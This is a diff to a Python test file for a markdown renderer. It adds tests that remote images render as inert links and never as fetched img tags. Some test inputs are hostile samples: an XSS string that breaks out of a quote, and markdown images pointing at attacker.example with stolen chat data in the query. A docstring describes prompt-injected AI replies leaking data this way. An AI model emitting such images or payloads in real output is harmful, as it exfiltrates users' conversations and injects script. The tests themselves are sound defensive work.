@@ -72,7 +72,7 @@ def test_protocol_relative_links_are_not_rendered_as_relative_links():
 
 def test_image_url_cannot_break_out_into_script():
     """An image URL with a quote must never end up inside an inline JS handler."""
-    (html,) = render("![x](https://a.example/');alert(1)//)")
+    (html,) = render("![x](/media/');alert(1)//)")
     assert "onclick" not in html
     assert "<img " in html
 
@@ -122,7 +122,23 @@ def test_images_and_links_still_render():
 
 
 def test_inline_code_in_alt_is_dropped_not_restored_into_attribute():
-    (html,) = render("![`x\"y`](https://a.example/i.png)")
+    (html,) = render("![`x\"y`](/media/selfies/i.png)")
     img = html.split("<img", 1)[1].split(">", 1)[0]
     assert "<code>" not in img
     assert "\u0000" not in html
+
+
+# --- #142: remote images are never fetched automatically -------------------------------------
+
+def test_remote_image_becomes_a_link_not_an_img():
+    """A prompt-injected reply must not make the browser fetch an attacker URL on render."""
+    (html,) = render("![x](https://attacker.example/p?d=secret-chat-data)")
+    assert "<img" not in html
+    assert '<a href="https://attacker.example/p?d=secret-chat-data"' in html
+    assert _event_handler_attrs(html) == []
+
+
+def test_remote_image_with_link_syntax_in_alt_stays_inert():
+    (html,) = render("![[a](https://e.com/x) b](https://attacker.example/i.png)")
+    assert "<img" not in html
+    assert _event_handler_attrs(html) == []
